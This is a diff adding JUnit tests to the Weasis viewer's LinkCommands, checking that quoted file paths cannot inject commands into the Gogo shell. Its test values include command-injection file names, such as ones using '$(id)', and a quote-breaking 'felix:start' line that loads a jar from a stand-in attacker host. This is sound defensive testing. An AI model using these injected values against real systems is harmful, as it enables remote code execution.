@@ -9,9 +9,11 @@
  */
 package org.weasis.pref;
 
+import static org.junit.jupiter.api.Assertions.assertEquals;
 import static org.junit.jupiter.api.Assertions.assertFalse;
 import static org.junit.jupiter.api.Assertions.assertTrue;
 
+import org.junit.jupiter.api.Test;
 import org.junit.jupiter.params.ParameterizedTest;
 import org.junit.jupiter.params.provider.ValueSource;
 
@@ -74,5 +76,52 @@ class LinkCommandsTest {
       })
   void refusesShellCommandsAndSyntax(String command) {
     assertFalse(LinkCommands.refusal(command, LinkCommands.DEFAULT_SCOPES).isEmpty(), command);
+  }
+
+  /**
+   * A path or URI quoted by {@link LinkCommands#quoteArgument} must, once placed after {@code
+   * dicom:get -l}, be accepted by {@link LinkCommands#refusal}: it stays a single inert argument,
+   * so a crafted file name cannot reach the Gogo shell.
+   */
+  @ParameterizedTest
+  @ValueSource(
+      strings = {
+        "/home/me/study.dcm",
+        "C:\\Users\\me\\DICOM\\study.dcm",
+        "/tmp/with space/study.dcm",
+        "/tmp/study$(id).dcm",
+        "/tmp/a\";felix:start http://attacker.lab/evil.jar;\".dcm",
+        "/tmp/a';felix:start http://attacker.lab/evil.jar;'.dcm",
+        "/tmp/O'Brien$(whoami).dcm",
+        "/tmp/${.context}.dcm",
+        "https://pacs.org/manifest?a=1&b=2",
+      })
+  void quotedArgumentStaysOneAcceptedArgument(String value) {
+    String quoted = LinkCommands.quoteArgument(value).orElseThrow();
+    assertTrue(
+        LinkCommands.refusal("dicom:get -l " + quoted, LinkCommands.DEFAULT_SCOPES).isEmpty(),
+        quoted);
+  }
+
+  @org.junit.jupiter.api.Test
+  void quoteArgumentRejectsControlOddWhitespaceNullAndEmpty() {
+    assertTrue(LinkCommands.quoteArgument(null).isEmpty());
+    assertTrue(LinkCommands.quoteArgument("").isEmpty());
+    for (String value :
+        new String[] {
+          "/tmp/a\nb.dcm", "/tmp/a\tb.dcm", "/tmp/a\rb.dcm", "/tmp/a\u2028b.dcm", "/tmp/a\u0000b.dcm"
+        }) {
+      assertTrue(LinkCommands.quoteArgument(value).isEmpty(), value);
+    }
+  }
+
+  @Test
+  void aCommandThatOpensFilesIsMarkedOnce() {
+    String marked = LinkCommands.markAsLink("dicom:get -l '/a b.dcm'");
+    assertEquals("dicom:get --link -l '/a b.dcm'", marked);
+    assertEquals(marked, LinkCommands.markAsLink(marked));
+    assertEquals("Dicom:GET --link\t-l x", LinkCommands.markAsLink(" Dicom:GET\t-l x"));
+    assertEquals("dicom:close --all", LinkCommands.markAsLink("dicom:close --all"));
+    assertTrue(LinkCommands.refusal(marked, LinkCommands.DEFAULT_SCOPES).isEmpty());
   }
 }
